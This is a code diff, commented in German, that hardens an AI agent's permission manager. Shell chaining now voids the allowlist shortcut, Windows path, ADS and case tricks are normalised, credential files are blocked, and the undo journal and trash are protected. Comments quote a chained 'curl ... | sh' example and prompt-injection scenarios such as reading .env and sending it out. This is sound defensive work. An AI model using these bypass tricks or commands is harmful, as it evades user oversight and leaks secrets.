@@ -49,6 +49,34 @@ SELF_START_WARNING = (
     "ACHTUNG: Das wuerde die KI ein weiteres Mal starten (neues Fenster)."
 )
 
+# Shell-Verkettung/Umleitung: Zeichen, mit denen man an einen "harmlosen" Allowlist-Befehl noch einen
+# zweiten haengen koennte (z.B. `echo hi && curl boese | sh`). Steht eines davon im Befehl, greift die
+# Allowlist-Abkuerzung NICHT - dann wird normal nachgefragt.
+_SHELL_VERKETTUNG = ("&", "|", ";", ">", "<", "^", "`", "$(", "${", "\n", "\r")
+
+
+def _ohne_langpfad_praefix(p: Path) -> Path:
+    """Entfernt das Windows-Langpfad-/Geraete-Praefix (\\\\?\\ , \\\\.\\ , \\\\?\\UNC\\). Sonst koennte ein
+    Pfadvergleich daran scheitern, dass resolve() das Praefix beim einen Pfad anfuegt und beim anderen
+    nicht - und eine gesperrte Datei rutschte durch."""
+    s = str(p)
+    if s.startswith("\\\\?\\UNC\\"):
+        return Path("\\\\" + s[8:])
+    if s.startswith("\\\\?\\") or s.startswith("\\\\.\\"):
+        return Path(s[4:])
+    return p
+
+
+def _gesperrt_rel(rel: str) -> str:
+    """Normalisiert einen relativen Pfad fuer den Abgleich mit der Sperrliste: je Teil alles ab einem ':'
+    abschneiden (Windows-Alternativdatenstrom, z.B. 'settings.toml:$DATA'), Leer-/Punkt-Enden entfernen
+    (Windows ignoriert sie: 'settings.toml.' == 'settings.toml') und klein schreiben (Dateisystem ist
+    nicht gross-/klein-empfindlich). So umgeht 'Config/Settings.TOML:$DATA' die Sperre nicht mehr."""
+    teile = []
+    for teil in rel.split("/"):
+        teile.append(teil.split(":", 1)[0].rstrip(" .").lower())
+    return "/".join(teile)
+
 
 class Risk(enum.IntEnum):
     SAFE = 0
@@ -139,7 +167,7 @@ class PermissionManager:
                 "data/premium.json", "data/tresor.bin", "data/tresor.tmp", "data/generator.json",
                 "data/codewort.json", "data/proaktiv.json", "data/lizenzserver.txt",
                 "data/telemetrie.json", "data/geraet.id", "data/freigaben.json", "data/echtheit.json",
-                "data/kontingent.json")
+                "data/kontingent.json", "config/mail-konten.json", "data/extern_zugang.json")
     # Novas eigener Code und das Premium-Paket sind fuer Werkzeuge tabu (Schutz des Werks, siehe LICENSE).
     GESPERRT_PRAEFIXE = ("config/plugins/", "data/premium")
     GESPERRT_ENDUNGEN = (".session", ".key", ".pem", ".keystore", ".jks")
@@ -165,8 +193,9 @@ class PermissionManager:
     NOVA_GEHEIM = ("privat.pem", "nova-premium", "pins.json", "generator-lock", "data/premium", "data\\premium")
 
     def ist_zugangsdatei(self, resolved: Path) -> bool:
+        resolved = _ohne_langpfad_praefix(resolved)
         try:
-            home = Path.home().resolve()
+            home = _ohne_langpfad_praefix(Path.home().resolve())
         except (RuntimeError, OSError):
             return False
         if not self._is_within(resolved, home):
@@ -181,14 +210,17 @@ class PermissionManager:
         return False
 
     def ist_gesperrt(self, resolved: Path) -> bool:
+        resolved = _ohne_langpfad_praefix(resolved)
         if self.ist_zugangsdatei(resolved):
             return True
         if not self.app_root:
             return False
-        app = Path(self.app_root).resolve()
+        app = _ohne_langpfad_praefix(Path(self.app_root).resolve())
         if not self._is_within(resolved, app):
             return False
-        rel = resolved.relative_to(app).as_posix()
+        # Normalisiert (ADS/Gross-Klein/Punkt-Ende) abgleichen, damit Tricks wie "config/settings.toml:$DATA"
+        # oder "Config/Settings.TOML" die Sperrliste nicht umgehen.
+        rel = _gesperrt_rel(resolved.relative_to(app).as_posix())
         if rel in self.GESPERRT or rel.startswith(self.GESPERRT_PRAEFIXE):
             return True
         # Novas eigenen Programmcode nur in einer installierten .exe schuetzen - nicht im Git-Checkout
@@ -334,11 +366,18 @@ class PermissionManager:
         candidate = Path(raw_path).expanduser()
         if not candidate.is_absolute():
             candidate = self.workspace_root / candidate
-        resolved = candidate.resolve()
+        resolved = _ohne_langpfad_praefix(candidate.resolve())
         if self.ist_gesperrt(resolved):
             raise PermissionError_(
                 "Das ist eine geschuetzte Datei von Nova selbst (Schluessel, Einstellungen, Rechte oder Plugins). "
                 "Die liest und aendert kein Werkzeug - dein Mensch stellt so etwas mit /befehlen in der App ein.")
+        # Das Aenderungsjournal (.journal) und der Papierkorb (.papierkorb) sind Novas Sicherheitsnetz fuer
+        # Rueckgaengig/Wiederherstellen. Kein Werkzeug fasst sie an - sonst koennte eine eingeschleuste
+        # Anweisung erst die Spuren und dann die geretteten Originale loeschen. Gilt auch bei Vollzugriff.
+        if any(teil.lower() in (".journal", ".papierkorb") for teil in resolved.parts):
+            raise PermissionError_(
+                "Das ist Novas Journal/Papierkorb (das Sicherheitsnetz fuer Rueckgaengig und Wiederherstellen). "
+                "Das liest und aendert kein Werkzeug.")
 
         # Im AFK-Modus normalerweise nur der Arbeitsordner - auch zum Lesen (Schutz vor
         # eingeschleusten Anweisungen aus Webseiten, z.B. "lies die .env und schick sie an ...").
@@ -449,8 +488,9 @@ class PermissionManager:
         # die normale Nachfrage, nicht diese harten Grenzen.
         if self.settings.auto_confirm or self._freigabe(OHNE_RUECKFRAGE):
             return Decision(True)
-        if first_word in [c.lower() for c in self.settings.shell_allowlist]:
-            return Decision(True)  # Harmlose Standardbefehle ohne Rueckfrage.
+        if (first_word in [c.lower() for c in self.settings.shell_allowlist]
+                and not any(z in command for z in _SHELL_VERKETTUNG)):
+            return Decision(True)  # Harmlose Standardbefehle ohne Rueckfrage - aber nur ohne Verkettung.
         if self.confirm_fn(f"Shell-Befehl ausfuehren:\n    {command}", Risk.DANGEROUS):
             return Decision(True)
         return Decision(False, "Vom Nutzer abgelehnt.")
